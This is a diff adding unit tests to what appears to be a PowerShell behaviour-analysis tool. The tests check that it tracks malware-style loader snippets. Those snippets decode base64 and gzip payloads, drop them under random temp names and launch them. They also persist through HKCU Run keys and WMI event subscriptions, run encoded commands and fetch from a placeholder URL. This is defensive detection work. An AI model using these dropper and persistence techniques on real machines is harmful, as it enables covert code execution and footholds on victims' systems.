@@ -359,6 +359,80 @@ class FollowedPowerShellTests(unittest.TestCase):
         _, _, disk = followed(r"powershell -File C:\Work\go.ps1", {"go.ps1": "sc C:\\Work\\w.txt $t.Substring($t.Length)"})
         self.assertNotIn(b"unknown", disk.get(r"c:\work\w.txt", b""))
 
+    def test_random_names_streams_subscriptions_and_registry_objects(self):
+        program = bytes(pe_fixture())
+        read = f"$d=[Convert]::FromBase64String('{base64.b64encode(program).decode()}')\n"
+        write = "\n[IO.File]::WriteAllBytes($p,$d); saps $p"
+        temp = r"$env:TEMP + '\' + "
+        for name in ("$p=Join-Path $env:TEMP ([guid]::NewGuid().ToString('N') + '.exe')",
+                     f"$p={temp}(New-Guid).Guid + '.exe'", f"$p={temp}$(Get-Random -Maximum 9999).ToString() + '.exe'",
+                     f"$p={temp}(-join (65..90 | Get-Random -Count 8 | % {{[char]$_}})) + '.exe'",
+                     f"$p={temp}[IO.Path]::GetRandomFileName() -replace '\\..*$'",
+                     f"$p={temp}(-join (1..4 | % {{ '{{0:x2}}' -f (Get-Random -Max 256) }})) + '.exe'",
+                     "$p=[IO.Path]::GetTempFileName() + '.exe'", "$p=(New-TemporaryFile).FullName"):
+            with self.subTest(name=name):
+                launches, _, disk = followed(r"powershell -File C:\Work\go.ps1", {"go.ps1": read + name + write})
+                (run, command, doubtful), = launches
+                self.assertEqual((run, doubtful), ("started", False))
+                self.assertEqual(disk[command.split('"')[1].casefold()], program)
+        for code in ("$f=[IO.File]::Create($p); $f.Write($d,0,$d.Length); $f.Close()",
+                     "$f=New-Object IO.FileStream $p,'Create'; $f.Write($d,0,$d.Length)",
+                     "$f=[IO.File]::Open($p,[IO.FileMode]::Create); $m=New-Object IO.MemoryStream(,$d); $m.CopyTo($f)"):
+            with self.subTest(code=code):
+                _, _, disk = followed(r"powershell -File C:\Work\go.ps1",
+                                      {"go.ps1": read + "$p='C:\\Work\\w.exe'\n" + code})
+                self.assertEqual(disk[r"c:\work\w.exe"], program)
+        run = r"HKCU:\Software\Microsoft\Windows\CurrentVersion\Run"
+        scheduled, ran = {("scheduled", r'"C:\Work\a.exe" z', False)}, started(r'"C:\Work\a.exe" z')
+        for code, expected in (
+                ("$w=[IO.File]::CreateText('C:\\Work\\x.bat'); $w.WriteLine('a.exe z'); $w.Close(); & C:\\Work\\x.bat", ran),
+                ("$w=New-Object IO.StreamWriter('C:\\Work\\x.bat'); $w.Write('a.exe z'); $w.Dispose(); & C:\\Work\\x.bat", ran),
+                ("Set-WmiInstance -Namespace root\\subscription -Class CommandLineEventConsumer "
+                 "-Arguments @{Name='U';CommandLineTemplate='C:\\Work\\a.exe z'}", scheduled),
+                ("$a=@{Name='U';ScriptingEngine='VBScript';ScriptText='CreateObject(\"WScript.Shell\").Run \"C:\\Work\\a.exe z\"'}\n"
+                 "New-CimInstance -Namespace root/subscription -ClassName ActiveScriptEventConsumer -Property $a", scheduled),
+                (f"cd {run}; Set-ItemProperty . U 'C:\\Work\\a.exe z'", scheduled),
+                (f"Push-Location {run}; New-ItemProperty -Path . -Name U -Value 'C:\\Work\\a.exe z'; Pop-Location", scheduled),
+                (f"(Get-Item '{run}').SetValue('U','C:\\Work\\a.exe z')", scheduled),
+                ("[Microsoft.Win32.Registry]::CurrentUser.OpenSubKey('Software\\Microsoft\\Windows\\CurrentVersion\\Run', $true)"
+                 ".SetValue('U','C:\\Work\\a.exe z')", scheduled),
+                ("Start-Process \u2013FilePath \u201cC:\\Work\\a.exe\u201d \u2013ArgumentList \u2018z\u2019", ran),
+                ("switch -Wildcard ('win10-x64') { '*x64' { saps C:\\Work\\a.exe z } '*x86' { saps C:\\Work\\b.exe } }", ran),
+                ("switch -Regex ('10.0') { '^10\\.' { saps C:\\Work\\a.exe z } default { saps C:\\Work\\b.exe } }", ran),
+                ("if ((Get-Random -Maximum 2) -eq 0) { saps C:\\Work\\a.exe z }", {(None, r'"C:\Work\a.exe" z', True)})):
+            with self.subTest(code=code[:80]):
+                launches, _, _ = followed(r"powershell -File C:\Work\go.ps1", {"go.ps1": code, "a.exe": program})
+                self.assertLessEqual(expected, launches)
+                self.assertNotIn(r'"C:\Work\b.exe"', {command for _, command, _ in launches})
+        steps = PowerShellTests.read(self, "$s=(New-Object Net.WebClient).OpenRead('http://x.invalid/s')")[1].observations
+        self.assertIn(("download-url", "http://x.invalid/s", False), steps)
+
+    def test_what_loaders_put_together(self):
+        program = bytes(pe_fixture())
+        coded = base64.b64encode(program).decode()
+        run = r"HKCU:\Software\Microsoft\Windows\CurrentVersion\Run"
+        ran = started(r'"C:\Work\a.exe" z')
+        doubted = {(None, r'"C:\Work\a.exe" z', True)}
+        scheduled = {("scheduled", r'"C:\Work\a.exe" z', False)}
+        for code, expected in (
+                (f"if ($x.Ok()) {{ $k='{run}'; $d='C:\\Work'; Set-ItemProperty -Path $k -Name U -Value \"$d\\a.exe z\" }}", doubted),
+                ("$s='saps C:\\Work\\a.exe z'; $e=[Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes($s)); "
+                 "powershell -enc $e", ran),
+                ("$l=@(); $l+='@echo off'; $l+='C:\\Work\\a.exe z'; $l | Out-File C:\\Work\\x.bat -Encoding ascii; "
+                 "& C:\\Work\\x.bat", ran),
+                ("$ok=$false; $i=0; if (-not $ok -and ($i -lt 3 -or $x)) { saps C:\\Work\\a.exe z }", ran),
+                (f"$ws=New-Object -ComObject WScript.Shell; $ws.RegWrite('HKCU\\{run[6:]}\\U', 'C:\\Work\\a.exe z')", scheduled),
+                ("$c=@{Dir='C:\\Work'}; saps (Join-Path $c.Dir a.exe) z", ran)):
+            with self.subTest(code=code[:80]):
+                launches, _, _ = followed(r"powershell -File C:\Work\go.ps1", {"go.ps1": code, "a.exe": program})
+                self.assertLessEqual(expected, launches)
+        code = (f"$d=[Convert]::FromBase64String('{base64.b64encode(gzip.compress(program)).decode()}')\n"
+                "$m=New-Object IO.MemoryStream; $m.Write($d,0,$d.Length); [void]$m.Seek(0,0)\n"
+                "$z=New-Object IO.Compression.GZipStream($m,[IO.Compression.CompressionMode]::Decompress)\n"
+                "$o=New-Object IO.MemoryStream; $z.CopyTo($o); [IO.File]::WriteAllBytes('C:\\Work\\w.exe',$o.ToArray())")
+        _, _, disk = followed(r"powershell -File C:\Work\go.ps1", {"go.ps1": code})
+        self.assertEqual(disk[r"c:\work\w.exe"], program)
+
 
 if __name__ == "__main__":
     unittest.main()
